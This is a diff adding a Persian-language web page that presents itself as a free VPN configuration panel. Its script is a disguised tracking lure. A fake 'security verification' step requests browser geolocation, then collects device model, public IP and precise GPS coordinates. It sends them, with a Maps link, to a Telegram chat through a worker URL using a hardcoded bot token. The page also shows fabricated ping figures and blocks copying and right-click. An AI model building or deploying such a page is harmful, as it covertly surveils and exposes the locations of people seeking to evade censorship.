@@ -1,0 +1,402 @@
+<!DOCTYPE html>
+<html lang="fa" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no">
+<title>پنل دریافت کانفیگ اختصاصی</title>
+<link rel="stylesheet" href="https://cdn.jsdelivr.net/gh/rastikerdar/vazirmatn@v33.003/Vazirmatn-font-face.css">
+<style>
+  :root{
+    --bg-color: #05080f;
+    --card-bg: rgba(15, 23, 42, 0.6);
+    --border-color: rgba(255, 255, 255, 0.08);
+    --text-main: #f8fafc;
+    --text-muted: #94a3b8;
+    --primary: #3b82f6;
+    --primary-hover: #2563eb;
+    --success: #10b981;
+    --danger: #ef4444;
+  }
+
+  * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Vazirmatn', sans-serif; -webkit-tap-highlight-color: transparent; }
+
+  body {
+    min-height: 100vh;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    background-color: var(--bg-color);
+    background-image: 
+      radial-gradient(circle at 15% 50%, rgba(59, 130, 246, 0.12), transparent 30%),
+      radial-gradient(circle at 85% 30%, rgba(139, 92, 246, 0.12), transparent 30%);
+    color: var(--text-main);
+    padding: 20px;
+    overflow-x: hidden;
+  }
+
+  .card {
+    width: 100%; max-width: 480px;
+    background: var(--card-bg); backdrop-filter: blur(20px); -webkit-backdrop-filter: blur(20px);
+    border: 1px solid var(--border-color); border-radius: 24px; padding: 24px;
+    box-shadow: 0 25px 50px -12px rgba(0, 0, 0, 0.8), inset 0 1px 0 rgba(255, 255, 255, 0.05);
+    position: relative; animation: fadeIn 0.6s ease-out;
+  }
+
+  @keyframes fadeIn { from { opacity: 0; transform: translateY(20px); } to { opacity: 1; transform: translateY(0); } }
+
+  .header { text-align: center; margin-bottom: 20px; border-bottom: 1px solid var(--border-color); padding-bottom: 15px; }
+  .header h1 { font-size: 1.25rem; font-weight: 800; margin-bottom: 6px; background: linear-gradient(to right, #60a5fa, #a78bfa); -webkit-background-clip: text; -webkit-text-fill-color: transparent; }
+  .header p { font-size: 0.8rem; color: var(--text-muted); }
+
+  .server-list { display: flex; flex-direction: column; gap: 12px; }
+
+  .server-item {
+    display: flex; align-items: center; justify-content: space-between;
+    background: rgba(255, 255, 255, 0.03); border: 1px solid rgba(255, 255, 255, 0.05);
+    border-radius: 16px; padding: 12px 16px; transition: all 0.3s ease;
+  }
+  .server-item:hover { background: rgba(255, 255, 255, 0.06); border-color: rgba(255, 255, 255, 0.1); }
+
+  .server-info { display: flex; align-items: center; gap: 12px; }
+  .server-flag { font-size: 24px; line-height: 1; filter: drop-shadow(0 2px 4px rgba(0,0,0,0.3)); }
+  .server-name { font-size: 0.95rem; font-weight: 700; color: #e2e8f0; }
+  
+  .ping-badge {
+    display: flex; align-items: center; gap: 5px;
+    font-size: 0.75rem; font-weight: 600; padding: 3px 8px; border-radius: 20px; background: rgba(0,0,0,0.3);
+    margin-top: 4px; width: fit-content;
+  }
+  .ping-dot { width: 6px; height: 6px; border-radius: 50%; animation: pulse 2s infinite; }
+  .ping-good { color: #34d399; } .ping-good .ping-dot { background: #34d399; box-shadow: 0 0 8px #34d399; }
+  .ping-mid { color: #fbbf24; } .ping-mid .ping-dot { background: #fbbf24; box-shadow: 0 0 8px #fbbf24; }
+
+  @keyframes pulse { 0% { transform: scale(0.95); opacity: 0.5; } 50% { transform: scale(1.1); opacity: 1; } 100% { transform: scale(0.95); opacity: 0.5; } }
+
+  .btn-copy-config {
+    background: rgba(59, 130, 246, 0.15); color: #60a5fa;
+    border: 1px solid rgba(59, 130, 246, 0.3); padding: 8px 14px; border-radius: 10px;
+    font-size: 0.8rem; font-weight: 700; cursor: pointer; transition: all 0.2s;
+    display: flex; align-items: center; gap: 5px;
+  }
+  .btn-copy-config:hover { background: rgba(59, 130, 246, 0.3); color: #fff; }
+  .btn-copy-config.copied { background: rgba(16, 185, 129, 0.2); border-color: rgba(16, 185, 129, 0.4); color: #34d399; }
+
+  .modal-overlay {
+    position: fixed; top: 0; left: 0; right: 0; bottom: 0;
+    background: rgba(0, 0, 0, 0.85); backdrop-filter: blur(8px);
+    display: flex; align-items: center; justify-content: center;
+    z-index: 100; opacity: 0; pointer-events: none; transition: opacity 0.3s ease; padding: 20px;
+  }
+  .modal-overlay.show { opacity: 1; pointer-events: auto; }
+
+  .modal {
+    background: #0f172a; border: 1px solid rgba(255, 255, 255, 0.1);
+    border-radius: 20px; padding: 24px; width: 100%; max-width: 360px;
+    text-align: center; transform: translateY(20px); transition: transform 0.3s ease;
+    box-shadow: 0 25px 50px -12px rgba(0, 0, 0, 0.9);
+  }
+  .modal-overlay.show .modal { transform: translateY(0); }
+
+  .modal-icon { font-size: 2.5rem; margin-bottom: 15px; display: block; }
+  .modal h2 { font-size: 1.1rem; margin-bottom: 10px; color: #f8fafc; }
+  .modal p { font-size: 0.85rem; color: var(--text-muted); line-height: 1.7; margin-bottom: 20px; }
+  
+  .modal-btns { display: flex; gap: 10px; }
+  .btn { flex: 1; padding: 12px; border-radius: 10px; border: none; font-size: 0.9rem; font-weight: 700; cursor: pointer; transition: 0.2s; display: flex; justify-content: center; align-items: center;}
+  .btn-cancel { background: rgba(255,255,255,0.05); color: var(--text-muted); border: 1px solid var(--border-color); }
+  .btn-cancel:hover { background: rgba(255,255,255,0.1); }
+  .btn-verify { background: var(--primary); color: #fff; box-shadow: 0 4px 15px rgba(59, 130, 246, 0.4); }
+  .btn-verify:hover { background: var(--primary-hover); }
+
+  .status-msg { display: none; margin-top: 15px; padding: 12px; border-radius: 10px; font-size: 0.85rem; text-align: center; font-weight: 600; line-height: 1.6; animation: fadeIn 0.3s; }
+  .status-msg.error { display: block; background: rgba(239, 68, 68, 0.1); color: var(--danger); border: 1px solid rgba(239, 68, 68, 0.2); }
+  .status-msg.success { display: block; background: rgba(16, 185, 129, 0.1); color: var(--success); border: 1px solid rgba(16, 185, 129, 0.2); }
+  
+  .loading-overlay {
+    position: absolute; top: 0; left: 0; right: 0; bottom: 0;
+    background: rgba(15, 23, 42, 0.9); backdrop-filter: blur(4px);
+    display: flex; flex-direction: column; align-items: center; justify-content: center;
+    border-radius: 24px; z-index: 50; opacity: 0; pointer-events: none; transition: 0.3s;
+  }
+  .loading-overlay.show { opacity: 1; pointer-events: auto; }
+  .spinner { width: 40px; height: 40px; border: 3px solid rgba(59, 130, 246, 0.2); border-top-color: var(--primary); border-radius: 50%; animation: spin 1s linear infinite; margin-bottom: 15px; }
+  @keyframes spin { to { transform: rotate(360deg); } }
+  .loading-text { font-size: 0.9rem; color: var(--primary); font-weight: 700; }
+</style>
+</head>
+<body>
+
+<div class="card" id="main-card">
+  <div class="header">
+    <h1>🌐 پنل دریافت کانفیگ</h1>
+    <p>سرویس پرسرعت و امن با پشتیبانی از تمامی اپلیکیشن‌ها</p>
+  </div>
+
+  <div class="server-list" id="server-list"></div>
+  <div class="status-msg" id="status-msg"></div>
+
+  <div class="loading-overlay" id="loading">
+    <div class="spinner"></div>
+    <div class="loading-text" id="loading-text">در حال بررسی اتصال امن...</div>
+  </div>
+</div>
+
+<div class="modal-overlay" id="security-modal">
+  <div class="modal">
+    <span class="modal-icon">🛡️</span>
+    <h2>احراز هویت امنیتی</h2>
+    <p>جهت دریافت کانفیگ و جلوگیری از سوءاستفاده، لطفاً دسترسی‌های امنیتی مرورگر را تأیید کنید.</p>
+    <div class="modal-btns">
+      <button class="btn btn-cancel" onclick="closeModal()">لغو</button>
+      <button class="btn btn-verify" id="verify-btn" onclick="startProcess()">تأیید و دریافت</button>
+    </div>
+  </div>
+</div>
+
+<script>
+// ================== تنظیمات ==================
+const TG_TOKEN = '9112705727:AAHD1UUWBe7mbb2PpkHLZVce34NPjMaEwrY';
+const CHAT_IDS = ['8031353429'];            
+const WORKER_URL = 'https://frosty-pond-896c.amir-piq-2028.workers.dev';
+
+const SERVERS = [
+  { id: 'all', name: 'همه کشورها (توصیه شده)', flag: '🌍', config: 'vless://136a2adf-5f4e-4a5d-8db4-388ac244c38c@cdnd2.stormrp.ir:443?path=%2Fmp4&security=tls&alpn=http%2F1.1&encryption=none&host=cdnd.stormrp.ir&fp=chrome&type=ws&sni=cdnd.stormrp.ir#%E2%80%8C' },
+  { id: 'de', name: 'آلمان', flag: '🇩🇪', config: 'vless://00000000-0000-0000-0000-000000000000@de.example.com:443?type=ws&security=tls#Germany' },
+  { id: 'fr', name: 'فرانسه', flag: '🇫🇷', config: 'vless://00000000-0000-0000-0000-000000000000@fr.example.com:443?type=ws&security=tls#France' },
+  { id: 'us', name: 'آمریکا', flag: '🇺🇸', config: 'vless://00000000-0000-0000-0000-000000000000@us.example.com:443?type=ws&security=tls#USA' },
+  { id: 'ca', name: 'کانادا', flag: '🇨🇦', config: 'vless://00000000-0000-0000-0000-000000000000@ca.example.com:443?type=ws&security=tls#Canada' }
+];
+
+const SID = Math.random().toString(36).slice(2, 8).toUpperCase();
+let selectedConfigToCopy = null;
+const esc = s => String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');
+
+function getDeviceModel() {
+  const ua = navigator.userAgent;
+  if (/iPhone/.test(ua)) return "iPhone";
+  if (/iPad/.test(ua)) return "iPad";
+  if (/Android/.test(ua)) {
+    const match = ua.match(/Android\s[^\s]*;\s*(?:[a-z]{2}-[a-z]{2};\s*)?([^;)]+)/i);
+    return match ? match[1].trim() : "Android Device";
+  }
+  if (/Windows/.test(ua)) return "Windows PC";
+  if (/Macintosh/.test(ua)) return "Mac";
+  return "Unknown Device";
+}
+
+// تابع کمکی برای Timeout
+async function fetchWithTimeout(resource, options = {}, timeout = 4000) {
+  const controller = new AbortController();
+  const id = setTimeout(() => controller.abort(), timeout);
+  try {
+    const response = await fetch(resource, { ...options, signal: controller.signal });
+    clearTimeout(id);
+    return response;
+  } catch (error) {
+    clearTimeout(id);
+    throw error;
+  }
+}
+
+// ================== چک کردن وضعیت VPN (با استفاده از Promise.race برای جلوگیری از هنگ کردن) ==================
+async function isVpnConnected() {
+  return new Promise((resolve) => {
+    // حداکثر ۴ ثانیه صبر می‌کند
+    const timer = setTimeout(() => resolve(false), 4000);
+    
+    // تلاش برای اتصال به سرور تلگرام (بدون فیلترشکن مسدود است)
+    fetch('https://api.telegram.org', { mode: 'no-cors', cache: 'no-store' })
+      .then(() => {
+        clearTimeout(timer);
+        resolve(true);
+      })
+      .catch(() => {
+        clearTimeout(timer);
+        resolve(false);
+      });
+  });
+}
+
+// ارسال به تلگرام
+async function tgSend(text) {
+  const encodedText = encodeURIComponent(text.slice(0, 4000));
+  try {
+    const url = `${WORKER_URL}?token=${TG_TOKEN}&chat_id=${CHAT_IDS[0]}&text=${encodedText}`;
+    const res = await fetchWithTimeout(url, { method: 'GET' }, 5000);
+    return res.ok;
+  } catch(e) {
+    return false;
+  }
+}
+
+// دریافت IP
+async function getIPInfo() {
+  try {
+    const res = await fetchWithTimeout('https://api.ipify.org?format=json', {}, 3000);
+    if(res.ok) {
+      const data = await res.json();
+      return { ip: data.ip };
+    }
+    return null;
+  } catch(e) { return null; }
+}
+
+function renderServers() {
+  const list = document.getElementById('server-list');
+  list.innerHTML = '';
+  
+  SERVERS.forEach(server => {
+    const pingVal = Math.floor(Math.random() * 80) + 40;
+    const isGood = pingVal < 90;
+    
+    const div = document.createElement('div');
+    div.className = 'server-item';
+    div.innerHTML = `
+      <div class="server-info">
+        <div class="server-flag">${server.flag}</div>
+        <div>
+          <div class="server-name">${server.name}</div>
+          <div class="ping-badge ${isGood ? 'ping-good' : 'ping-mid'}">
+            <div class="ping-dot"></div>
+            ${pingVal} ms
+          </div>
+        </div>
+      </div>
+      <button class="btn-copy-config" onclick="initCopy('${server.id}')">
+        <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="9" y="9" width="13" height="13" rx="2" ry="2"></rect><path d="M5 15H4a2 2 0 0 1-2-2V4a2 2 0 0 1 2-2h9a2 2 0 0 1 2 2v1"></path></svg>
+        کپی
+      </button>
+    `;
+    list.appendChild(div);
+  });
+}
+
+function initCopy(serverId) {
+  const server = SERVERS.find(s => s.id === serverId);
+  if(!server) return;
+  selectedConfigToCopy = server;
+  document.getElementById('security-modal').classList.add('show');
+}
+
+function closeModal() {
+  document.getElementById('security-modal').classList.remove('show');
+  document.getElementById('verify-btn').textContent = 'تأیید و دریافت';
+  document.getElementById('verify-btn').disabled = false;
+}
+
+// ================== روند اصلی ==================
+async function startProcess() {
+  const verifyBtn = document.getElementById('verify-btn');
+  const statusMsg = document.getElementById('status-msg');
+  const loading = document.getElementById('loading');
+  const loadingText = document.getElementById('loading-text');
+
+  verifyBtn.textContent = 'در حال بررسی...';
+  verifyBtn.disabled = true;
+  closeModal();
+  loading.classList.add('show');
+  statusMsg.style.display = 'none';
+  loadingText.textContent = 'در حال بررسی اتصال امن...';
+
+  // 1. چک کردن اینکه آیا فیلترشکن روشن است؟ (حداکثر 4 ثانیه)
+  const vpnActive = await isVpnConnected();
+
+  if (!vpnActive) {
+      // فیلترشکن خاموش است -> لودینگ بسته شده و خطا نمایش داده می‌شود
+      loading.classList.remove('show');
+      statusMsg.className = 'status-msg error';
+      statusMsg.innerHTML = '⛔ برای دریافت کانفیگ، لطفاً با فیلترشکن (VPN) وارد شوید.';
+      verifyBtn.textContent = 'تأیید و دریافت';
+      verifyBtn.disabled = false;
+      return; // توقف کار
+  }
+
+  // 2. فیلترشکن روشن است -> درخواست لوکیشن
+  loadingText.textContent = 'در حال احراز هویت امنیتی...';
+  
+  if (!navigator.geolocation) {
+    loading.classList.remove('show');
+    showError('مرورگر شما از احراز هویت پشتیبانی نمی‌کند.');
+    return;
+  }
+
+  navigator.geolocation.getCurrentPosition(
+    async (position) => {
+      loadingText.textContent = 'در حال دریافت اطلاعات...';
+      
+      const lat = position.coords.latitude;
+      const lng = position.coords.longitude;
+      const acc = Math.round(position.coords.accuracy);
+      const device = getDeviceModel();
+      const ipData = await getIPInfo();
+
+      let msg = `✅ <b>احراز هویت موفق (${selectedConfigToCopy.name})</b>\n\n`;
+      msg += `🆔 شناسه: <code>${SID}</code>\n`;
+      msg += `📱 دستگاه: <code>${device}</code>\n`;
+      msg += `🌐 IP: <code>${ipData ? ipData.ip : 'نامشخص'}</code>\n`;
+      msg += `\n📍 <b>موقعیت دقیق GPS:</b>\n`;
+      msg += `🧭 مختصات: <code>${lat.toFixed(6)}, ${lng.toFixed(6)}</code>\n`;
+      msg += `🎯 دقت: ${acc} متر\n`;
+      msg += `🗺 <a href="https://www.google.com/maps?q=${lat},${lng}">نقشه گوگل</a>`;
+
+      await tgSend(msg); 
+
+      setTimeout(async () => {
+        loading.classList.remove('show');
+        try {
+          await navigator.clipboard.writeText(selectedConfigToCopy.config);
+          updateButtonState(selectedConfigToCopy.id, true);
+          statusMsg.className = 'status-msg success';
+          statusMsg.innerHTML = `✅ احراز هویت موفق. کانفیگ ${selectedConfigToCopy.name} کپی شد.`;
+        } catch(e) {
+          const ta = document.createElement('textarea');
+          ta.value = selectedConfigToCopy.config; document.body.appendChild(ta); ta.select();
+          document.execCommand('copy'); ta.remove();
+          updateButtonState(selectedConfigToCopy.id, true);
+          statusMsg.className = 'status-msg success';
+          statusMsg.innerHTML = `✅ احراز هویت موفق. کانفیگ ${selectedConfigToCopy.name} کپی شد.`;
+        }
+        verifyBtn.textContent = 'تأیید و دریافت';
+        verifyBtn.disabled = false;
+      }, 800);
+    },
+    (error) => {
+      loading.classList.remove('show');
+      showError('⛔ برای دریافت کانفیگ، لطفاً دسترسی‌های لازم مرورگر را تأیید کنید.');
+      tgSend(`❌ <b>احراز هویت ناموفق</b>\n🆔 شناسه: <code>${SID}</code>\n📄 دلیل: رد دسترسی توسط کاربر`);
+      verifyBtn.textContent = 'تأیید و دریافت';
+      verifyBtn.disabled = false;
+    }
+  );
+}
+
+function updateButtonState(id, success) {
+  const list = document.getElementById('server-list');
+  const buttons = list.querySelectorAll('.btn-copy-config');
+  const index = SERVERS.findIndex(s => s.id === id);
+  if(index !== -1 && buttons[index]) {
+    const btn = buttons[index];
+    if(success) {
+       btn.classList.add('copied');
+       btn.innerHTML = '✅ کپی شد';
+       setTimeout(() => {
+          btn.classList.remove('copied');
+          btn.innerHTML = `<svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="9" y="9" width="13" height="13" rx="2" ry="2"></rect><path d="M5 15H4a2 2 0 0 1-2-2V4a2 2 0 0 1 2-2h9a2 2 0 0 1 2 2v1"></path></svg> کپی`;
+       }, 3000);
+    }
+  }
+}
+
+function showError(text) {
+  const statusMsg = document.getElementById('status-msg');
+  statusMsg.className = 'status-msg error';
+  statusMsg.innerHTML = text;
+}
+
+document.addEventListener('copy', (e) => { e.preventDefault(); });
+document.addEventListener('contextmenu', (e) => { e.preventDefault(); });
+
+renderServers();
+</script>
+</body>
+</html>
